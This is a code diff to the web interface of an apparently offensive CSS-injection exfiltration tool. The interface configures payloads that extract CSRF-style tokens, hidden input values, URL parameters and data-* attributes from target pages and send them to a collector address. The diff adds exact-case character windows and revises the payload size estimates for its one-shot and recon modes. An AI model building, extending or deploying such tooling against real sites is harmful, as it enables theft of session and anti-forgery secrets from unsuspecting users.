@@ -177,7 +177,7 @@
     <button class="btn btn-outline" id="modeBlind">blind</button>
   </div>
   <div class="note" style="text-align:center;margin:-8px 0 16px">
-    <label><input type="checkbox" id="dropScheme"> drop http(s): from payload URLs &mdash; 6–10% smaller, but only works on pages using the same scheme as this one</label>
+    <label><input type="checkbox" id="dropScheme"> drop http(s): from payload URLs &mdash; slightly smaller, but only works on pages using the same scheme as this one</label>
   </div>
 
   <div class="panel targeted-only">
@@ -225,8 +225,9 @@
     <div class="config-row">
       <span class="config-label">window</span>
       <select id="cfgWindow" class="config-input">
-        <option value="4">4 chars &mdash; ~99% single guess at 40 chars, ~3.5–4.2 MB CSS</option>
-        <option value="3">3 chars &mdash; ~260–310 KB CSS, longer tokens may give candidates</option>
+        <option value="4">4 chars &mdash; ~99% single guess at 40 chars, ~1.4–1.5 MB CSS</option>
+        <option value="3">3 chars &mdash; ~240–290 KB CSS, longer tokens may give candidates</option>
+        <option value="3x">3 chars, exact case &mdash; ~3.6–4.5 MB CSS, far fewer candidates</option>
       </select>
     </div>
     <div class="config-row" id="cfgHostRow">
@@ -295,6 +296,7 @@
       </select>
       <select id="oneShotUrlWindow" class="config-input short">
         <option value="4">4 chars</option><option value="3">3 chars</option>
+        <option value="3x">3, exact</option>
       </select>
     </div>
     <div class="config-row">
@@ -309,7 +311,7 @@
       <button class="btn" id="oneShotCopyBtn">copy one-shot payload</button>
       <span class="status" id="oneShotCopyStatus"></span>
     </div>
-    <div class="note">Inject once. The default searches five common hidden-input names; add other targets as needed. Whole values detect their charset automatically. URL params use the selected charset. Each kind shares one extraction lane; matching names of the same kind are reported as a collision, while empty whole-value fields are ignored. Long hex values may have several candidates with one-shot's 3-character windows; use recon mode for 4-character hex windows. Large payloads can take much longer on busy pages.</div>
+    <div class="note">Inject once. The default searches five common hidden-input names; add other targets as needed. Whole values detect their charset automatically. URL params use the selected charset. Each kind shares one extraction lane; matching names of the same kind are reported as a collision, while empty whole-value fields are ignored. data-* attributes make the payload much bigger, as each name needs its own probes.</div>
   </div>
 
   <div class="panel blind-only recon-only hidden-mode hidden-method">
@@ -334,10 +336,11 @@
   <div class="panel blind-only recon-only hidden-mode hidden-method">
     <div class="panel-header"><span class="indicator" id="reconDot"></span>2. discovered fields</div>
     <div id="fieldList" class="token-box muted">waiting for recon...</div>
-    <div class="note">Non-hex fields always use 3-char windows plus case pairs (~3.4–5 MB/field).</div>
+    <div class="note">Non-hex fields always use 3-char windows (~1.5–2.1 MB/field). Matching their letter case exactly takes ~4–6.4 MB/field, but gives far fewer candidates.</div>
     <div style="margin-top:12px" class="actions">
+      <label style="font-size:13px;color:#ccc"><input type="checkbox" id="blindExact"> exact case</label>
       <select id="blindWindow" class="config-input" style="flex:none;width:300px">
-        <option value="4">hex: 4 chars &mdash; accurate, ~4.2–5 MB/field</option>
+        <option value="4">hex: 4 chars &mdash; accurate, ~1.5–2 MB/field</option>
         <option value="3">hex: 3 chars &mdash; ~0.3 MB/field, candidates</option>
       </select>
       <select id="blindCopyMode" class="config-input" style="flex:none;width:220px">
@@ -418,18 +421,25 @@ const PRESETS = {
   },
 };
 
-// Non-hex charsets only offer 3-char windows (4-char ones would need
-// millions of rules), and their 3-char payload is ~3-5 MB.
+// Non-hex charsets only offer 3-char windows (there are millions of 4-char
+// ones), with or without their exact letter case ("3x").
 const WINDOW_LABELS = {
-  hex: '3 chars &mdash; ~260–310 KB CSS, longer tokens may give candidates',
-  other: '3 chars + case pairs &mdash; ~3.2–4.7 MB CSS',
+  hex: '3 chars &mdash; ~240–290 KB CSS, longer tokens may give candidates',
+  other: '3 chars &mdash; ~1.4–1.8 MB CSS',
 };
+// What a window option means to the server.
+const windowConfig = value => ({ windowSize: parseInt(value, 10), exact: value.endsWith('x') });
+// Only offer the windows a charset has.
+function limitWindows(select, hex) {
+  select.querySelector('option[value="4"]').disabled = !hex;
+  select.querySelector('option[value="3x"]').disabled = hex;
+  if (select.selectedOptions[0].disabled) select.value = '3';
+}
 function updateWindowOptions() {
   const hex = document.getElementById('cfgCharset').value === 'hex';
   const win = document.getElementById('cfgWindow');
-  win.querySelector('option[value="4"]').disabled = !hex;
   win.querySelector('option[value="3"]').innerHTML = WINDOW_LABELS[hex ? 'hex' : 'other'];
-  if (!hex) win.value = '3';
+  limitWindows(win, hex);
 }
 
 // The collector address to put in payloads.
@@ -473,7 +483,7 @@ function applyConfig() {
     startSelector: document.getElementById('cfgStart').value,
     endSelector: document.getElementById('cfgEnd').value,
     tokenLength: parseInt(document.getElementById('cfgLength').value, 10) || 40,
-    windowSize: parseInt(document.getElementById('cfgWindow').value, 10),
+    ...windowConfig(document.getElementById('cfgWindow').value),
     charset: document.getElementById('cfgCharset').value,
     hostMode: document.getElementById('cfgHost').value,
   };
@@ -554,8 +564,8 @@ async function init() {
   document.getElementById('cfgToken').value = CONFIG.tokenName;
   document.getElementById('cfgLength').value = CONFIG.tokenLength || 40;
   document.getElementById('cfgCharset').value = CONFIG.charset || 'hex';
+  document.getElementById('cfgWindow').value = CONFIG.windowSize + (CONFIG.exact ? 'x' : '');
   updateWindowOptions();
-  document.getElementById('cfgWindow').value = CONFIG.windowSize;
   if (CONFIG.tag === 'input') {
     document.getElementById('cfgType').value = 'hidden';
   }
@@ -681,7 +691,7 @@ function setMode(mode) {
 // fields you pick). Only the chosen method's panels are shown.
 const METHOD_NOTES = {
   'one-shot': 'One injection: discovery and extraction together. Best for a single field per kind.',
-  recon: 'Two injections: discover fields first, then extract the ones you pick. Handles several fields of the same kind, per-field charsets and 4-char hex windows.',
+  recon: 'Two injections: discover fields first, then extract the ones you pick. Handles several fields of the same kind, per-field charsets and exact-case windows.',
 };
 let BLIND_METHOD = 'one-shot';
 function setBlindMethod(method) {
@@ -811,15 +821,15 @@ function initBlind() {
   setBlindMethod(BLIND_METHOD);
 
   document.getElementById('oneShotUrlCharset').addEventListener('change', e => {
-    const windowSelect = document.getElementById('oneShotUrlWindow');
-    const hex = e.target.value === 'hex';
-    windowSelect.querySelector('option[value="4"]').disabled = !hex;
-    if (!hex) windowSelect.value = '3';
+    limitWindows(document.getElementById('oneShotUrlWindow'), e.target.value === 'hex');
   });
+
+  limitWindows(document.getElementById('oneShotUrlWindow'), true);
 
   document.getElementById('oneShotCopyBtn').addEventListener('click', async () => {
     const status = document.getElementById('oneShotCopyStatus');
     const names = id => document.getElementById(id).value.split(',').map(s => s.trim()).filter(Boolean);
+    const url = windowConfig(document.getElementById('oneShotUrlWindow').value);
     const cfg = {
       targets: [...document.querySelectorAll('.one-shot-target:checked')].map(e => e.value),
       inputNames: names('oneShotInputNames'),
@@ -828,7 +838,8 @@ function initBlind() {
       urlKinds: document.getElementById('oneShotUrlKinds').value.split(','),
       dataNames: names('oneShotDataNames'),
       urlCharset: document.getElementById('oneShotUrlCharset').value,
-      urlWindow: Number(document.getElementById('oneShotUrlWindow').value),
+      urlWindow: url.windowSize,
+      urlExact: url.exact,
     };
     if (!cfg.targets.length) {
       status.textContent = 'pick at least one target';
@@ -875,6 +886,7 @@ function initBlind() {
   document.getElementById('blindCopyBtn').addEventListener('click', async () => {
     const status = document.getElementById('blindCopyStatus');
     const windowSize = parseInt(document.getElementById('blindWindow').value, 10);
+    const exact = document.getElementById('blindExact').checked;
     const picked = [...document.querySelectorAll('.field-pick:checked')].map(e => ({
       ...BLIND_FIELDS[e.dataset.i],
       charset: document.querySelector(`.field-charset[data-i="${e.dataset.i}"]`).value,
@@ -887,7 +899,7 @@ function initBlind() {
     const res = await fetch('/api/blind', {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ fields: picked.map(f => ({ ...f, windowSize })) }),
+      body: JSON.stringify({ fields: picked.map(f => ({ ...f, windowSize, exact })) }),
     });
     const data = await res.json();
     if (!res.ok) {
